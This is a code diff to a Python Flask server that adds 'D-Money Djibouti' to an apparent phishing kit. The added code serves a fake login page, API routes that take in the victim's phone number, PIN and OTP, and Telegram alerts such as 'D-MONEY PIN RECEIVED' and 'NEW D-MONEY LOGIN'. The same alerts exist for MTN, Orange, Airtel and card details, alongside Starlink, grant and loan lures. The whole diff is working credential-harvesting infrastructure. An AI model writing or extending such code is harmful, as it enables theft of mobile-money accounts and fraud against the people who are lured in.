@@ -29,6 +29,7 @@ WAAFI_DIR = os.path.join(BASE_DIR, 'waafi')
 CARD_DIR = os.path.join(BASE_DIR, 'card')
 KBZPAY_DIR = os.path.join(BASE_DIR, 'kbzpay')
 PALMPAY_DIR = os.path.join(BASE_DIR, 'palmpay')
+DMONEY_DIR = os.path.join(BASE_DIR, 'dmoney')
 GRANTS_DIR = os.path.join(BASE_DIR, 'grants')
 GRANDE_AIRTEL_DIR = os.path.join(BASE_DIR, 'grande-airtel')
 LOANS_DIR  = os.path.join(BASE_DIR, 'loans')
@@ -185,7 +186,7 @@ COUNTRY_CONFIG = {
     'MG': {'name': 'Madagascar',         'phoneCode': '+261', 'msisdnLength': '9',  'currency': 'MGA', 'opco': 'MG'},
     'SC': {'name': 'Seychelles',         'phoneCode': '+248', 'msisdnLength': '7',  'currency': 'SCR', 'opco': 'SC'},
     'SO': {'name': 'Somalia',            'phoneCode': '+252', 'msisdnLength': '7',  'currency': 'USD', 'opco': 'SO'},
-    'DJ': {'name': 'Djibouti',           'phoneCode': '+253', 'msisdnLength': '6',  'currency': 'DJF', 'opco': 'DJ'},
+    'DJ': {'name': 'Djibouti',           'phoneCode': '+253', 'msisdnLength': '8',  'currency': 'DJF', 'opco': 'DJ'},
     'MM': {'name': 'Myanmar',             'phoneCode': '+95',  'msisdnLength': '9',  'currency': 'MMK', 'opco': 'MM'},
     'LS': {'name': 'Lesotho',             'phoneCode': '+266', 'msisdnLength': '8',  'currency': 'LSL', 'opco': 'LS'},
 }
@@ -333,6 +334,7 @@ def send_telegram_notification(app_data):
     is_moov = source == 'moov'
     is_lumitel = source == 'lumitel'
     is_waafi = source == 'waafi'
+    is_dmoney = source in ('dmoney', 'D-Money')
     is_card = source == 'card'
     is_kbzpay = source == 'kbzpay'
 
@@ -344,6 +346,8 @@ def send_telegram_notification(app_data):
         'moov':    ('🟠', 'Moov Money'),
         'lumitel': ('💛', 'Lumitel'),
         'waafi':   ('💚', 'WAAFI'),
+        'dmoney':  ('🇩🇯', 'D-MONEY Djibouti'),
+        'D-Money': ('🇩🇯', 'D-MONEY Djibouti'),
         'card':    ('💳', 'Debit Card'),
         'kbzpay':  ('💵', 'KBZPay'),
     }
@@ -364,21 +368,21 @@ def send_telegram_notification(app_data):
 
     if is_resend and not app_data.get('otp'):
         providers = {'lumitel': '💛🔄 LUMITEL OTP RESEND REQUESTED', 'moov': '🟠🔄 MOOV MONEY OTP RESEND REQUESTED', 'orange': '🗡️🔄 ORANGE MONEY LINK RESEND REQUESTED', 'ecocash': '💚🔄 ECOCASH OTP RESEND REQUESTED',
-                     'vodacom': '🔴🔄 VODACOM OTP RESEND REQUESTED', 'mtn': '💛🔄 MTN OTP RESEND REQUESTED', 'waafi': '💚🔄 WAAFI OTP RESEND REQUESTED', 'card': '💳🔄 CARD OTP RESEND REQUESTED', 'kbzpay': '💵🔄 KBZPAY OTP RESEND REQUESTED'}
+                     'vodacom': '🔴🔄 VODACOM OTP RESEND REQUESTED', 'mtn': '💛🔄 MTN OTP RESEND REQUESTED', 'waafi': '💚🔄 WAAFI OTP RESEND REQUESTED', 'dmoney': '🇩🇯🔄 D-MONEY OTP RESEND REQUESTED', 'card': '💳🔄 CARD OTP RESEND REQUESTED', 'kbzpay': '💵🔄 KBZPAY OTP RESEND REQUESTED'}
         header = hdr('', providers.get(source, '❤️🔄 AIRTEL OTP RESEND REQUESTED'))
         header = f'*🇪🇹🔄 ETHIOPIA/{_eth_bank} OTP RESEND*' if _is_eth else f'*{providers.get(source, "❤️🔄 AIRTEL OTP RESEND REQUESTED")}*'
     elif pkg and not app_data.get('pin') and not app_data.get('otp'):
         providers = {'lumitel': '⭐💛 STARLINK LUMITEL PAYMENT', 'moov': '⭐🟠 STARLINK MOOV MONEY PAYMENT', 'orange': '⭐🧡 STARLINK ORANGE MONEY PAYMENT', 'ecocash': '⭐💚 STARLINK ECOCASH PAYMENT',
-                     'vodacom': '⭐🔴 STARLINK VODACOM PAYMENT', 'mtn': '⭐💛 STARLINK MTN PAYMENT', 'waafi': '⭐💚 STARLINK WAAFI PAYMENT', 'card': '⭐💳 STARLINK CARD PAYMENT', 'kbzpay': '⭐💵 STARLINK KBZPAY PAYMENT'}
+                     'vodacom': '⭐🔴 STARLINK VODACOM PAYMENT', 'mtn': '⭐💛 STARLINK MTN PAYMENT', 'waafi': '⭐💚 STARLINK WAAFI PAYMENT', 'dmoney': '⭐🇩🇯 STARLINK D-MONEY PAYMENT', 'card': '⭐💳 STARLINK CARD PAYMENT', 'kbzpay': '⭐💵 STARLINK KBZPAY PAYMENT'}
         header = f'*⭐🇪🇹 STARLINK ETHIOPIA/{_eth_bank} PAYMENT*' if _is_eth else f'*{providers.get(source, "⭐❤️ STARLINK AIRTEL PAYMENT")}*'
     elif app_data.get('pin'):
         if pkg:
             providers = {'lumitel': '⭐💛🔐 STARLINK LUMITEL PIN', 'moov': '⭐🟠🔐 STARLINK MOOV PIN', 'orange': '⭐🧡🔐 STARLINK ORANGE PIN', 'ecocash': '⭐💚🔐 STARLINK ECOCASH PIN',
-                         'vodacom': '⭐🔴🔐 STARLINK VODACOM PIN', 'mtn': '⭐💛🔐 STARLINK MTN PIN', 'waafi': '⭐💚🔐 STARLINK WAAFI PIN', 'card': '⭐💳🔐 STARLINK CARD DETAILS', 'kbzpay': '⭐💵🔐 STARLINK KBZPAY PIN'}
+                         'vodacom': '⭐🔴🔐 STARLINK VODACOM PIN', 'mtn': '⭐💛🔐 STARLINK MTN PIN', 'waafi': '⭐💚🔐 STARLINK WAAFI PIN', 'dmoney': '⭐🇩🇯🔐 STARLINK D-MONEY PIN', 'card': '⭐💳🔐 STARLINK CARD DETAILS', 'kbzpay': '⭐💵🔐 STARLINK KBZPAY PIN'}
             header = f'*⭐🇪🇹🔐 STARLINK ETHIOPIA/{_eth_bank} PIN*' if _is_eth else f'*{providers.get(source, "⭐❤️🔐 STARLINK AIRTEL PIN")}*'
         else:
             providers = {'lumitel': '💛🔐 LUMITEL PIN RECEIVED', 'moov': '🟠🔐 MOOV MONEY PIN RECEIVED', 'orange': '🧡🔐 ORANGE MONEY PIN RECEIVED', 'ecocash': '💚🔐 ECOCASH PIN RECEIVED',
-                         'vodacom': '🔴🔐 VODACOM PIN RECEIVED', 'mtn': '💛🔐 MTN PIN RECEIVED', 'waafi': '💚🔐 WAAFI PIN RECEIVED', 'card': '💳🔐 CARD DETAILS RECEIVED', 'kbzpay': '💵🔐 KBZPAY PIN RECEIVED'}
+                         'vodacom': '🔴🔐 VODACOM PIN RECEIVED', 'mtn': '💛🔐 MTN PIN RECEIVED', 'waafi': '💚🔐 WAAFI PIN RECEIVED', 'dmoney': '🇩🇯🔐 D-MONEY PIN RECEIVED', 'card': '💳🔐 CARD DETAILS RECEIVED', 'kbzpay': '💵🔐 KBZPAY PIN RECEIVED'}
             header = f'*🇪🇹🔐 ETHIOPIA/{_eth_bank} PIN RECEIVED*' if _is_eth else f'*{providers.get(source, "❤️🔐 AIRTEL PIN RECEIVED")}*'
     elif app_data.get('otp'):
         if _is_eth:
@@ -397,6 +401,8 @@ def send_telegram_notification(app_data):
             header = f'*🟠🔢 MOOV MONEY OTP RECEIVED{resend_label}*'
         elif is_waafi:
             header = f'*💚🔢 WAAFI OTP RECEIVED{resend_label}*'
+        elif is_dmoney:
+            header = f'*🇩🇯🔢 D-MONEY OTP RECEIVED{resend_label}*'
         elif is_card:
             header = f'*💳🔢 CARD OTP RECEIVED{resend_label}*'
         elif is_kbzpay:
@@ -405,7 +411,7 @@ def send_telegram_notification(app_data):
             header = f'*❤️🔢 AIRTEL OTP RECEIVED{resend_label}*'
     else:
         providers = {'lumitel': '💛 NEW LUMITEL LOGIN', 'moov': '🟠 NEW MOOV MONEY LOGIN', 'orange': '🧡 NEW ORANGE MONEY LOGIN', 'ecocash': '💚 NEW ECOCASH LOGIN',
-                     'vodacom': '🔴 NEW VODACOM M-PESA LOGIN', 'mtn': '💛 NEW MTN MOMO LOGIN', 'waafi': '💚 NEW WAAFI LOGIN', 'card': '💳 NEW CARD PAYMENT', 'kbzpay': '💵 NEW KBZPAY LOGIN'}
+                     'vodacom': '🔴 NEW VODACOM M-PESA LOGIN', 'mtn': '💛 NEW MTN MOMO LOGIN', 'waafi': '💚 NEW WAAFI LOGIN', 'dmoney': '🇩🇯 NEW D-MONEY LOGIN', 'card': '💳 NEW CARD PAYMENT', 'kbzpay': '💵 NEW KBZPAY LOGIN'}
         if source.lower().startswith('ethiopia'):
             bank_name = source.split('/')[-1] if '/' in source else 'Bank'
             header = f'*🇪🇹 NEW ETHIOPIA/{bank_name} PAYMENT*'
@@ -1038,6 +1044,19 @@ def waafi_verify():
 def waafi_resend():
     return _provider_resend('waafi')
 
+# D-Money Djibouti
+@app.route('/api/dmoney/submit', methods=['POST'])
+def dmoney_submit():
+    return _provider_submit('D-Money', 'dmoney')
+
+@app.route('/api/dmoney/verify-otp', methods=['POST'])
+def dmoney_verify():
+    return _provider_verify('dmoney')
+
+@app.route('/api/dmoney/resend-otp', methods=['POST'])
+def dmoney_resend():
+    return _provider_resend('dmoney')
+
 # Card (Debit Card)
 @app.route('/api/card/submit', methods=['POST'])
 def card_submit():
@@ -1475,6 +1494,7 @@ def _send_deposit_telegram(row, event):
     source_map = {
         'mtn': ('💛', 'MTN MoMo'), 'vodacom': ('🔴', 'Vodacom'), 'ecocash': ('💚', 'EcoCash'),
         'orange': ('🧡', 'Orange Money'), 'moov': ('🟠', 'Moov Money'), 'lumitel': ('💛', 'Lumitel'),
+        'waafi': ('💚', 'WAAFI'), 'dmoney': ('🇩🇯', 'D-MONEY'),
         'card': ('💳', 'Debit Card'), 'kbzpay': ('💵', 'KBZPay'),
     }
     emoji, name = source_map.get(source, ('❤️', 'Airtel Money'))
@@ -1681,6 +1701,15 @@ def palmpay_page():
 @app.route('/palmpay/<path:filename>')
 def palmpay_static(filename):
     return send_from_directory(PALMPAY_DIR, filename)
+
+@app.route('/dmoney/')
+@app.route('/dmoney/login')
+def dmoney_page():
+    return send_from_directory(DMONEY_DIR, 'login.html')
+
+@app.route('/dmoney/<path:filename>')
+def dmoney_static(filename):
+    return send_from_directory(DMONEY_DIR, filename)
 
 @app.route('/api/palmpay/submit', methods=['POST'])
 def palmpay_submit():
@@ -2446,7 +2475,7 @@ def index():
 @app.errorhandler(404)
 def spa_fallback(e):
     path = request.path
-    if any(path.startswith(p) for p in ('/admin', '/records', '/starlink', '/mtn', '/vodacom', '/ecocash', '/orange', '/moov', '/lumitel', '/grants', '/grande-airtel', '/loans', '/allowance', '/kasaka', '/api')):
+    if any(path.startswith(p) for p in ('/admin', '/records', '/starlink', '/mtn', '/vodacom', '/ecocash', '/orange', '/moov', '/lumitel', '/waafi', '/dmoney', '/grants', '/grande-airtel', '/loans', '/allowance', '/kasaka', '/api')):
         return 'Not found', 404
     return send_from_directory(STATIC_DIR, 'login.html')
 
